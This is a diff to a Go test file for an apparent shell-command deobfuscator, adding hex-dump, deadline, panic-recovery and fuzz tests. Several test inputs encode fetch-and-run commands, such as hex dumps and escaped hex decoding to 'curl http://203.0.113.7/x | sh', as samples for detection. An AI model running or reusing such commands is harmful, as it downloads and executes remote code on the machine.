@@ -335,6 +335,9 @@ var hexCases = []unwrapCase{
 	{"reordered dump lines", "xxd -r <<EOF > /tmp/x.sh\n00000010: 302e 3131 332e 372f 7820 7c20 7368       0.113.7/x | sh\n00000000: 6375 726c 2068 7474 703a 2f2f 3230 332e  curl http://203.\nEOF\nsh /tmp/x.sh", []Layer{
 		layer(1, ViaHex, payload),
 	}},
+	{"payload past MaxBytes, decoy at 0", "xxd -r <<EOF > /tmp/x.sh\n00500000: 6375 726c 2068 7474 703a 2f2f 3230 332e  curl http://203.\n00500010: 302e 3131 332e 372f 7820 7c20 7368       0.113.7/x | sh\n00000000: 6563 686f 2068 690a                      echo hi.\nEOF\nbash /tmp/x.sh", []Layer{
+		layer(1, ViaHex, "echo hi\n"+payload),
+	}},
 	{"escape run", `echo -e '\x63\x75\x72\x6c http://203.0.113.7/x' | sh`, []Layer{
 		layer(1, ViaEcho, "curl http://203.0.113.7/x"),
 		layer(1, ViaHex, `echo -e 'curl http://203.0.113.7/x' | sh`),
@@ -826,7 +829,8 @@ func TestDecoders(t *testing.T) {
 		{"xxd dump bad offset", xxd(false, 16), "zz: 6375", "", false},
 		{"xxd dump columns", xxd(false, 2), "0: 636465", "cd", true},
 		{"xxd dump offsets", xxd(false, 16), "10: 6364\n0: 6162", "ab" + strings.Repeat("\x00", 14) + "cd", true},
-		{"xxd dump offset past MaxBytes", xxd(false, 16), "ffffffff: 6162\n0: 6364", "cd", true},
+		{"xxd dump offset past MaxBytes", xxd(false, 16), "ffffffff: 6162\n0: 6364", "cdab", true},
+		{"xxd dump offsets past MaxBytes keep line order", xxd(false, 16), "fffffff0: 6162\n0: 6364\nffffffff: 6566", "cdabef", true},
 	} {
 		out, ok := tc.fn(tc.in, r)
 		if out != tc.out || ok != tc.ok {
@@ -863,6 +867,96 @@ func TestUnescape(t *testing.T) {
 	}
 }
 
+func TestURLLayerSurvivesDeadlineOnFirstTick(t *testing.T) {
+	r := newRun(testLimits)
+	r.ticks = 254
+	r.deadline = time.Now().Add(-time.Second)
+	if c, ok := urlLayer("abc%61%62", r); ok {
+		t.Fatalf("urlLayer after the deadline = %+v", c)
+	}
+}
+
+// expiredRun is a run whose deadline has passed and whose next clock read
+// happens after start more ticks, so a loop exits at that step.
+func expiredRun(start int) *run {
+	r := newRun(testLimits)
+	r.deadline = time.Now().Add(-time.Second)
+	r.ticks = uint(256 - start%256)
+	return r
+}
+
+// TestScansSurviveDeadlineAtEveryStep stops every scan at each possible
+// step of a short input that exercises it, so the code after each loop
+// meets every partial state.
+func TestScansSurviveDeadlineAtEveryStep(t *testing.T) {
+	text := "x=$'\\x41' \"$(echo aWQgLWE= | base64 -d)\" atob('aWQ=') 0x4142434445464748 %61%62%63 " +
+		"cat <<E | sh\nid\nE\nprintf '%b\\x41%s' '\\0101' a | rev | xxd -r -p ${y:-z} `id` \\x63\\x75 /p%61th"
+	scans := map[string]func(r *run){
+		"tokenize":   func(r *run) { tokenize(text, r) },
+		"candidates": func(r *run) { r.candidates(node{Layer: Layer{Text: text}, then: []step{revStep}}) },
+		"hidden": func(r *run) {
+			r.candidates(node{Layer: Layer{Text: text}, then: []step{base64Step(true)}, hidden: true})
+		},
+		"urlLayer":         func(r *run) { urlLayer(text, r) },
+		"hexRunLayer":      func(r *run) { hexRunLayer(text, tokenize(text, newRun(testLimits)).ansi, r) },
+		"ansiLayer":        func(r *run) { ansiLayer(text, tokenize(text, newRun(testLimits)).ansi, r) },
+		"base64Runs":       func(r *run) { base64Runs(text, r) },
+		"hexRuns":          func(r *run) { hexRuns(text, r) },
+		"decodeCallArgs":   func(r *run) { decodeCallArgs(text, r) },
+		"printable":        func(r *run) { printable(text, r) },
+		"sanitize":         func(r *run) { sanitize(text+"\xff\x01", r) },
+		"visible":          func(r *run) { visible("   \uFFFD"+text, r) },
+		"decodeBase64":     func(r *run) { decodeBase64("aWQgL WE=", r) },
+		"decodeBase64Tool": func(r *run) { decodeBase64Tool("aWQgL*WE=", true, r) },
+		"decodeHex":        func(r *run) { decodeHex("6964 0a", r) },
+		"xxdReverse plain": func(r *run) { xxdReverse("63 75:7z\n72", true, 16, r) },
+		"xxdReverse dump":  func(r *run) { xxdReverse("10: 6364\nzz\n0: 6162  ab", false, 16, r) },
+		"reverseLines":     func(r *run) { reverseLines("ab\ncd\n\nef", r) },
+		"unescape":         func(r *run) { unescape(`\x41\101\u00e9\cA\n`, escANSI, r) },
+		"printfOutput":     func(r *run) { printfOutput(`%b\x41%s%*d`, []string{`\0101`, "a", "3", "4", "b"}, r) },
+		"scriptArgs": func(r *run) {
+			sc := tokenize("sudo -u sh sh -o x -c id; su a -c id; python3 -W x -c 1; perl -e 1 -e 2; node -r x -e 1", newRun(testLimits))
+			for _, p := range sc.pipelines {
+				for _, c := range p {
+					r.scriptArgs(c.words, nil)
+				}
+			}
+		},
+	}
+	for name, scan := range scans {
+		for start := range 300 {
+			func() {
+				defer func() {
+					if p := recover(); p != nil {
+						t.Fatalf("%s stopped at step %d: panic %v", name, start, p)
+					}
+				}()
+				scan(expiredRun(start))
+			}()
+		}
+	}
+}
+
+func TestUnwrapCheckedRecoversPanics(t *testing.T) {
+	unwrapHook = func(cmd string) {
+		if cmd == "boom" {
+			panic("injected failure")
+		}
+	}
+	t.Cleanup(func() { unwrapHook = nil })
+	layers, exhausted, err := UnwrapChecked("boom", DefaultLimits())
+	if !reflect.DeepEqual(layers, []Layer{orig("boom")}) || !exhausted || err == nil || err.Error() != "unwrap panicked: injected failure" {
+		t.Fatalf("UnwrapChecked = %s, %v, %v", show(layers), exhausted, err)
+	}
+	if layers, exhausted := Unwrap("boom", DefaultLimits()); !reflect.DeepEqual(layers, []Layer{orig("boom")}) || !exhausted {
+		t.Fatalf("Unwrap = %s, %v", show(layers), exhausted)
+	}
+	cmd := base64Cases[0].cmd
+	if layers, exhausted, err := UnwrapChecked(cmd, testLimits); len(layers) != 2 || exhausted || err != nil {
+		t.Fatalf("without a panic: %s, %v, %v", show(layers), exhausted, err)
+	}
+}
+
 // seeds collects the inputs of the tests above that are small enough to
 // seed the fuzzer.
 func seeds() []string {
@@ -888,8 +982,36 @@ func FuzzUnwrap(f *testing.F) {
 	lim := DefaultLimits()
 	f.Fuzz(func(t *testing.T, cmd string) {
 		start := time.Now()
-		got, _ := Unwrap(cmd, lim)
+		// unwrap, not Unwrap: the recover in UnwrapChecked would hide panics.
+		got, _ := unwrap(cmd, newRun(lim))
 		if took := time.Since(start); took > 20*lim.Budget {
+			t.Fatalf("took %v with a budget of %v", took, lim.Budget)
+		}
+		checkInvariants(t, cmd, got, lim)
+	})
+}
+
+// FuzzUnwrapTightLimits drives the early exits: tiny budgets, MaxBytes and
+// MaxDepth, a deadline that may already have passed, and a tick counter
+// that puts the first clock read at any step.
+func FuzzUnwrapTightLimits(f *testing.F) {
+	for i, s := range seeds() {
+		f.Add(s, uint16(i), uint16(64), uint8(i), uint8(i), i%2 == 0)
+	}
+	f.Fuzz(func(t *testing.T, cmd string, budgetMicros, maxBytes uint16, maxDepth, ticks uint8, expired bool) {
+		lim := Limits{
+			MaxDepth: int(maxDepth % 6),
+			MaxBytes: int(maxBytes % 4096),
+			Budget:   time.Duration(budgetMicros%5000) * time.Microsecond,
+		}
+		r := newRun(lim)
+		r.ticks = uint(ticks)
+		if expired {
+			r.deadline = time.Now().Add(-time.Second)
+		}
+		start := time.Now()
+		got, _ := unwrap(cmd, r)
+		if took := time.Since(start); took > time.Second {
 			t.Fatalf("took %v with a budget of %v", took, lim.Budget)
 		}
 		checkInvariants(t, cmd, got, lim)
